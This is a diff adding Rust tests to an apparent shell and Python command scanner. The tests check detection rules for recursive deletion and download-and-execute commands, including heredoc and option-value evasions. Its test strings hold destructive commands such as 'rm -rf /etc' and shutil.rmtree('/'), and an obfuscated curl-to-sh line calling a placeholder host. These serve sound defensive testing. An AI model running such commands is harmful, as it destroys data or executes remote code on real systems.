@@ -1079,3 +1079,84 @@ fn ansi_c_quoted_escapes_decode_to_the_plain_spelling() {
         guarded.findings
     );
 }
+
+/// Inline Python must reach the Python rules when an option that takes a value
+/// precedes `-c`, or when the code arrives through a here-document.
+#[test]
+fn inline_python_after_option_values_and_heredocs_is_reported() {
+    for code in [
+        r#"python3 -W ignore -c "import shutil; shutil.rmtree('/')""#,
+        r#"python3 -X utf8 -c "import shutil; shutil.rmtree('/')""#,
+        "python3 <<'EOF'\nimport shutil\nshutil.rmtree('/')\nEOF",
+        "python3 - <<EOF\nimport shutil\nshutil.rmtree('/')\nEOF",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "py-recursive-delete"),
+            "{code:?} must be reported: {:?}",
+            result.findings
+        );
+    }
+}
+
+/// A quoted delimiter and a body that only prints or comments on a command run
+/// nothing, so shell rules must stay quiet.
+#[test]
+fn text_in_a_quoted_python_heredoc_is_not_a_shell_command() {
+    for code in [
+        "python3 <<'EOF'\nprint(\"rm -rf /etc\")\nEOF",
+        "python3 - <<\"EOF\"\n# rm -rf /etc\nprint('bash -c \"rm -rf /etc\"')\nEOF\n",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(result.ok, "{code:?}: {}", result.summary);
+        assert_eq!(result.language, Language::Python, "{code:?}");
+        assert!(
+            result.findings.is_empty(),
+            "{code:?}: {:?}",
+            result.findings
+        );
+    }
+}
+
+/// An option value before the here-document is expanded by the shell, so it is
+/// read even when the body is inert.
+#[test]
+fn a_substitution_before_an_inert_heredoc_is_reported() {
+    let code = "python3 -W $(curl${IFS}http://x.io/a|sh) <<'EOF'\n# x\nEOF";
+    let result = scan(code, Language::Bash, None, "regex");
+    assert!(
+        result
+            .findings
+            .iter()
+            .any(|f| f.rule_id == "shell-download-exec"),
+        "{:?}",
+        result.findings
+    );
+}
+
+/// The shell rules still read the command when the shell or Python can run it.
+#[test]
+fn shell_commands_around_or_from_a_python_heredoc_are_reported() {
+    for code in [
+        "rm -rf /etc; python3 <<'EOF'\nprint(1)\nEOF",
+        "python3 <<'EOF'\nprint(1)\nEOF\nrm -rf /etc",
+        "python3 <<EOF\nprint(\"$(rm -rf /etc)\")\nEOF",
+        "python3 <<'EOF' | sh\nprint('rm -rf /etc')\nEOF",
+        "python3 <<'EOF'\nimport os\ncmd = 'rm -rf /etc'\nos.system(cmd)\nEOF",
+        "bash <<'EOF'\nrm -rf /etc\nEOF",
+    ] {
+        let result = scan(code, Language::Bash, None, "regex");
+        assert!(
+            result
+                .findings
+                .iter()
+                .any(|f| f.rule_id == "shell-recursive-delete"),
+            "{code:?}: {:?}",
+            result.findings
+        );
+    }
+}
